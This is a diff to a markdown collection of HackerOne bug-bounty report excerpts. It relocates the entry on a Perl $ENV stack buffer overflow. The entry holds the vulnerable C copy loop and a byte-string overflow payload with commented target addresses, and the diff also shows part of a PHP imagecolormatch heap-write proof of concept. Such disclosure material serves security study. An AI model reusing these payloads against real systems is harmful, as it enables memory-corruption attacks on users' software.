@@ -234,6 +234,31 @@ Source: `hackerone/reports/2021/1084342.md` (https://hackerone.com/reports/10843
     MISC:https://python-security.readthedocs.io/vuln/ctypes-buffer-overflow-pycarg_repr.html
 ```
 
+## #272497 Perl $ENV Key Stack Buffer Overflow — ibb — $1,500 — Stack Overflow
+Source: `hackerone/reports/2019/272497.md` (https://hackerone.com/reports/272497)
+
+```
+    char szBuffer[1024];
+    LPSTR *lpPtr;
+    int index, length = strlen(lpStr)+1;
+```
+
+```
+    for(index = 0; lpStr[index] != '\0' && lpStr[index] != '='; ++index)
+    szBuffer[index] = lpStr[index];
+```
+
+```
+    "\x41\x41\x41\x41" .
+    "\x78\x6e\x3b\x6e" .    # perl526!exit (6E3B6E78)
+    "\x43\x43\x43\x43" .
+    "\x4e\x1d\x1e\x03" .    # exit code (52305230)
+    "\x45\x45\x45\x45" . 
+    "\x46\x46\x46\x46" . 
+    "\x47\x47\x47\x47" . 
+    "\x30\x2c\x3a\x6e";     # perl526!win32_getpid (6e3a2c30)
+```
+
 ## #478368 imagecolormatch Out Of Bounds Write on Heap  — ibb — $1,500 — Memory Corruption - Generic
 Source: `hackerone/reports/2020/478368.md` (https://hackerone.com/reports/478368)
 
@@ -263,31 +288,6 @@ $img2 = imagecreate(0xfff, 0xfff);
 imagecolorallocate($img2, 0, 0, 0);
 imagesetpixel($img2, 0, 0, 255);
 imagecolormatch($img1, $img2);
-```
-
-## #272497 Perl $ENV Key Stack Buffer Overflow — ibb — $1,500 — Stack Overflow
-Source: `hackerone/reports/2019/272497.md` (https://hackerone.com/reports/272497)
-
-```
-    char szBuffer[1024];
-    LPSTR *lpPtr;
-    int index, length = strlen(lpStr)+1;
-```
-
-```
-    for(index = 0; lpStr[index] != '\0' && lpStr[index] != '='; ++index)
-    szBuffer[index] = lpStr[index];
-```
-
-```
-    "\x41\x41\x41\x41" .
-    "\x78\x6e\x3b\x6e" .    # perl526!exit (6E3B6E78)
-    "\x43\x43\x43\x43" .
-    "\x4e\x1d\x1e\x03" .    # exit code (52305230)
-    "\x45\x45\x45\x45" . 
-    "\x46\x46\x46\x46" . 
-    "\x47\x47\x47\x47" . 
-    "\x30\x2c\x3a\x6e";     # perl526!win32_getpid (6e3a2c30)
 ```
 
 ## #476179 Buffer over-write in finfo_open with malformed magic file. — ibb — $1,500 — Heap Overflow
